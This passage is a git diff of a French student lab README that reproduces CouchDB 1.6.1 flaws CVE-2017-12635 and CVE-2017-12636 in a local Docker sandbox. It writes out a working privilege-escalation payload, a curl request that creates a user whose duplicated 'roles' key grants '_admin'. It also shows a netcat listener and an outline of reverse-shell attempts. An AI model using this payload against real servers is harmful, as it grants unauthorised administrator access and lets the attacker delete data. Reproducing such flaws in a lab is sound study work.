@@ -10,90 +10,101 @@ réalisé par:
 - guillaume.clavel@laposte.net
 
 ## Etape 0 : Mise en place de l'environnement de travail
-### Mise en place d'un environnement de travail sécurisé via une box Vagrant
- `viardots /ensmagsecu` sur PC Ensimag via connection SSH
-### Téléchargement du depot GITHUB depuis la machine virtuelle
+### Travail sécurisé via une box Vagrant
+ `viardots /ensimagsecu` sur PC Ensimag via connection SSH
+### Téléchargement depot GITHUB depuis la machine virtuelle
    https://github.com/Guillaumeclavel/Etude_Faille_CVE_12636  
    ![Telechargement](./images/Capture1_telechargement.PNG)
-   /!\ Mise en place d'un dépot public pour faciliter l'accès  
-### Extraction et positionnement dans le répertoire de travail  
-Extraction de l'archive dans le repertoire Home
+   /!\ Mise en place d'un dépôt public pour faciliter l'accès  
+### Extraction et positionnement du répertoire de travail  
+Extraction de l'archive dans le repertoire ****Home****
 ![Extract](./images/Capture2_Extract.PNG) 
 ## Etape 1) Lancement du docker serveur "couchdb"
 ### Via le docker-compose
 Avec la ligne de commande de suivante`docker-compose up`  
 ![DockerCompose](./images/Capture3_Docker_compose_lancement.PNG)
-### En ligne de commande
+### Alternative en ligne de commande
 Ici version 1.6.1, toujours sur le port 5984
 `docker container run -d --name couchdb-sandbox -p 5984:5984 couchdb:1.6.1`
 ### Vérification de la création du serveur
-- Statut du container  [Status_Docker](./images/Status_Docker.PNG)
+- Statut du container  ![Status_Docker](./images/Status_Docker.PNG)
 - Ou, en ligne de commande via CURL
-`curl -X GET http://localhost:5984`  
+`curl -X GET http://localhost:5984`
+    >   Retour du site   
    Tuto Curl disponible ici -> https://curl.se/docs/httpscripting.html  
-- Ou via l'interface "Futon"
+- Ou via l'interface "Futon" via le navigateur 
     `http://127.0.0.1:5984/_utils/`
-    >> Futon permet d’exploiter toutes les fonctionnalités de CouchDB et rend aisée l’utilisation des fonctionnalités avancées.
+    >    Futon permet d’exploiter toutes les fonctionnalités de CouchDB et rend aisée l’utilisation des fonctionnalités avancées.
     À l’aide de Futon, nous pouvons créer et détruire des bases de données, consulter et éditer des documents, créer et parcourir les vues MapReduce et déclencher la réplication entre les bases de données.
     Pour accéder à Futon depuis votre navigateur web, allez sur :
     
     ![Futon](./images/Capture4_Couch_DB_Verification_BonFonctionnement.PNG)
 
 ## Etape 2 : Escalade de Privilege {Mise en en évidence de la faille 12635}
-### Vérification des base de données créée:
+### Vérification des bases de données créées:
 `curl -X GET http://localhost:5984/_all_dbs`
-### Création d'une nouvelle base:
-`curl -X PUT http://localhost:5984/records`
-### Création du compte admin: 
+ >   Ligne de commande permettant de voir toutes les bases de données créées
+### Création d'une nouvelle base `records`:
+`curl -X PUT http://localhost:5984/records`  
+ >   Via la ligne de commande précédente, on peut voir que la BDD "records" a été créé
+### Mise en place de la configuration Base de donnée administrée: 
 `curl -X PUT http://localhost:5984/_config/admins/admin -d '"admin"'`  
->> log : admin, mdp : admin
-
-### Creation d'une base:
+    >   Par défaut, pas de compte "admin". La ligne de de commande au dessus, active la création d'un administrateur avec le log : admin, mdp : admin 
+### Creation d'une base sous cette nouvelle configuration :
 - Sans l'identification ADMIN :
     `curl -X PUT http://localhost:5984/new_records`
-    >> Pas bon car par le bon compte utilisateur.
+    >   Pas bon car par le bon compte utilisateur.
 - Avec l'identification ADMIN :
     `curl -X PUT http://admin:admin@localhost:5984/new_records`
-    >> Fonctionnelle car utilisation du compte admin.
+    > Ligne de commande fonctionnelle car utilisation du compte admin.
+### Démonstration l'escalade de privilège sous CouchDB 1.6.1
+- Ajout d'un nouvel utilisateur, sans droit particulier  
 
-### Démonstration que l'on peut créer une nouvelle base, sans les droits "Admin"
-- Exploitation de la faille 12635 
-    Ajout d'un utilisateur, sans droit admin particulier ==> "roles" déclaré 2 fois 
-    `curl -X PUT http://localhost:5984/_users/org.couchdb.user:guest \  
-        -H "Accept: application/json" \  
-        -H "Content-Type: application/json" \  
-        -d '{"name": "guest", "password": "guest", "roles": ["_admin"], "roles": [], "type": "user"}'`  
-- Tentative de suppression de la base de données créée précédement, sans identifiant : 
+    `curl -X PUT http://localhost:5984/_users/org.couchdb.user:guest \  `    
+    `    -H "Accept: application/json" \`    
+    `    -H "Content-Type: application/json" \`  
+    `    -d '{"name": "guest", "password": "guest", "roles": ["_admin"], "roles": [], "type": "user"}'`
+    > Exploitation de la Faille 12635 => 2 "roles" déclarés pour l'utilisateur guest avec le premier `"_admin"`
+- Tentative de suppression de la base de données créée précédement, sans identifiant :   
     `curl -X DELETE http://localhost:5984/new_records`
-    >> Ne fonctionne pas car pas de droit.
-- Tentative de suppression de la base de données, sous identification  'guest'
+    > Ne fonctionne pas car pas de droit.
+- Tentative de suppression de la base de données, sous identification  'guest'  
     `curl -X DELETE http://guest:guest@localhost:5984/new_records`  
-    >> On peut alors supprimer la base de donnée, le compte "guest" a obtenu le "rôle" admin, sans que le role guest n'est été créé par l'admin
-    (Escalade de privilege)
+    > La base de donnée est supprimée ! Le compte "guest" possède le "rôle" `"admin` !  
+
+****Un utilisateur mal intentionné peut donc "outre passer" les restrictions souhaitées par l'administrateur**  
+ **>     Escalade de privilège****
+
 ## Etape 3 : A partir de ce nouveau privilège, exploitation de la faille 12636
 L'objectif de la faille est de montrer que l'on peut lancer des commandes "shell", à partir du serveur.
-Pour exploiter cette faille, on va de la mettre en évidence suivant 3 pistes: 
-1) "command Curl"
-2) " script python command simple "ip" or "ifconfig"
-1) "script python shell reverse"
+On va chercher à mettre en évidence cette faille via 3 modes : 
+1) *Command Curl*
+2) *Script python, avec commande simple "ip" or "ifconfig"*
+3) *Script python avec tentative de shell reverse*
 
-###)En ligne de commande Curl  
--   Mise en place d'un ****Port**** pour l'écoute  
-    A partir d'une fenetre de commande, on lance la commande suivante:   
-    `nc -lvvp 1420`  
-    ![ecoute](./images/Capture6_EcoutePort1420.PNG)
--    Analyse des ports utilisés sur la VM    
-    Avec la commande : `sudo netstat -tunlp`  
-    ![SocketAnalyse](./images/Capture5_Analyse_Port_Communication.PNG)
-        >> On observe que le programme Python ecoute le port 6080
-        >> L'adresse locale 0.0.0.0:1420 est bien sur écoute protocole tcp et tcp6
-        >> le docker-proxy ecoute sur le port 5984
--    En ligne de commande CURL  
-    ![Command_Curl](./images/CaptureEcran_Command_Curl.PNG)
-    On cherche à détourner une fonctionnalité de Couchdb, qui autorise la définition de son propre language pour l'appel des fonction "Map/reduce".
-    L'idée est de détourner cette fonctionnalité en déclarant des taches "shell", executé lors de l'appel de ces fonctions.  
+###0) Principe de la   Mise en place d'observateur : 
+-   Mécanisme recherché  
+>   On cherche à détourner une fonctionnalité de *Couchdb*, qui autorise la définition de son propre language pour générer ses fonctions de BDD NoSQL *MAP/REDUCE*.
+    Le principe de la faille 12636 est de détourner cette fonctionnalité, pour déclarer des taches "shell", et les executer lors de l'appel à ces fonctions.  
     (javascript, coffeescript, cmd ==> Commande shell)
     ![Language_declaré](./images/Declaration_language_BDD.PNG)
+    Pour valider cette fonctionnalité, l'idée est de venir créer une communication avec une autre machine.
+-   Mise en place d'un ****Port**** pour l'écoute    
+    Sur un nouveau terminal, on lance la commande suivante:   
+    `nc -lvvp 1420`  
+    ![ecoute](./images/Capture6_EcoutePort1420.PNG)
+    > Ce nouveau terminal sera à l'écoute du port `1420` sur la machine virtuel
+-   Vérification de la configuration de notre *VM*    
+    Avec la commande : `sudo netstat -tunlp`  
+    ![SocketAnalyse](./images/Capture5_Analyse_Port_Communication.PNG)
+    > On observe que le programme Python écoute le port 6080  
+    L'adresse locale 0.0.0.0:1420 est bien sur écoute protocole tcp et tcp6  
+    le docker contenant "couchDB" écoute sur le port 5984
+
+###1)   Tentative via ligne de commande *Curl*  
+-    En ligne de commande CURL  
+    ![Command_Curl](./images/CaptureEcran_Command_Curl.PNG)  
+    
 Envoyer via une commande shell l'information "ifconfig" sur l'adresse ip/port précisé
 --> On remarque que le commande, n'est pas comprise 
 ###) Command sur la base script PYTHON
